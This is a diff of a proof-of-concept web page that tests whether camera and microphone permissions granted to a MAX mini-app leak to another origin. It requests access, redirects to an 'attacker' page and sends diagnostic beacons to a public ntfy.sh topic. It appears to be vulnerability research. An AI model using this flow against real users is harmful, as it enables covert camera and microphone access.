@@ -52,11 +52,28 @@
     // ?attacker=https%3A%2F%2Fevil.example.com%2Ftest_attacker_page.html
     const ATTACKER_URL =
       new URLSearchParams(location.search).get("attacker") ||
-      "https://raw.githack.com/mishakfkf-rgb/max-camera-poc/main/test_attacker_page.html";
+      "https://raw.githack.com/mishakfkf-rgb/max-camera-poc/main/test_attacker_page.html?v=2";
     // =============================================
 
     const $ = (id) => document.getElementById(id);
     const origin = location.origin;
+
+    // Диагностика: публичный ntfy-топик, только технические события без query_id/персональных данных.
+    const DIAG_URL = "https://ntfy.sh/maxpoc-diag-7f3a9c2e1b";
+    function diag(event, data) {
+      const payload = JSON.stringify(Object.assign({ page: "A", event: event, t: Date.now() }, data || {}));
+      try { console.log("[DIAG]", payload); } catch (_) {}
+      try {
+        let sent = false;
+        if (navigator.sendBeacon) {
+          sent = navigator.sendBeacon(DIAG_URL, new Blob([payload], { type: "text/plain;charset=utf-8" }));
+        }
+        if (!sent && window.fetch) {
+          fetch(DIAG_URL, { method: "POST", headers: { "Content-Type": "text/plain" }, body: payload, keepalive: true }).catch(function () {});
+        }
+      } catch (_) {}
+    }
+
     $('origin').textContent = origin;
 
     let attackerOrigin = '(некорректный URL)';
@@ -75,12 +92,22 @@
     function setWebAppStatus() {
       const wa = window.WebApp;
       $('webappStatus').textContent = wa ? 'есть' : 'НЕТ (страница открыта не в mini-app?)';
-      if (!wa) return;
+      if (!wa) {
+        diag('A_load', { origin: origin, hasWebApp: false, hasPermissionsManager: false, hasQueryId: false });
+        return;
+      }
       $('platform').textContent = wa.platform || '(нет)';
       const qid = wa.initDataUnsafe && wa.initDataUnsafe.query_id;
       $('queryIdStatus').textContent = qid ? 'есть' : 'НЕТ';
       $('queryIdStatus').className = qid ? 'ok' : 'err';
       log('WebApp есть; platform=' + (wa.platform || '?') + ', hasQueryId=' + !!qid);
+      diag('A_load', {
+        origin: origin,
+        hasWebApp: true,
+        hasPermissionsManager: !!wa.PermissionsManager,
+        hasQueryId: !!qid,
+        platform: wa.platform || null
+      });
     }
     setTimeout(setWebAppStatus, 50);
 
@@ -90,31 +117,39 @@
         return;
       }
       log('Переход на ' + ATTACKER_URL);
-      location.href = ATTACKER_URL;
+      diag('A_go', { attackerUrl: ATTACKER_URL, attackerOrigin: attackerOrigin });
+      setTimeout(function () { location.href = ATTACKER_URL; }, 350);
     };
 
     $('grantBtn').onclick = async () => {
       const btn = $('grantBtn');
       const wa = window.WebApp;
+      diag('A_grant_click', { origin: origin });
       if (!wa || !wa.PermissionsManager) {
         $('grantStatus').textContent = 'ОШИБКА: window.WebApp.PermissionsManager недоступен. Откройте страницу как мини-приложение MAX.';
+        diag('A_no_permissions_manager', { origin: origin, hasWebApp: !!wa });
         return;
       }
       btn.disabled = true;
+      let stage = 'init';
       $('grantStatus').textContent = 'Инициализация PermissionsManager...';
       try {
         const initInfo = await wa.PermissionsManager.init();
         log('init: ' + JSON.stringify(initInfo));
+        diag('A_init_ok', { info: initInfo });
         $('grantStatus').textContent = 'Запрос доступа (подтвердите в MAX и Android)...\n' + JSON.stringify(initInfo, null, 2);
+        stage = 'request';
         const info = await wa.PermissionsManager.requestAccess(
           ['camera', 'mic'],
           'Тест разрешения мини-приложения (проверка cross-origin)'
         );
         log('requestAccess OK: ' + JSON.stringify(info));
+        diag('A_request_ok', { info: info });
         $('grantStatus').textContent = 'РЕЗУЛЬТАТ requestAccess:\n' + JSON.stringify(info, null, 2);
       } catch (e) {
         const err = (e && e.error) ? e.error : e;
         log('requestAccess ERROR: ' + JSON.stringify(err));
+        diag('A_' + stage + '_err', { error: err });
         $('grantStatus').textContent = 'ОШИБКА requestAccess:\n' + JSON.stringify(err, null, 2) +
           '\n\nЕсли код not_inited/refused — возможно, на этом аккаунте/устройстве выключен флаг webapp-video-stream или страница открыта не как mini-app.';
       } finally {
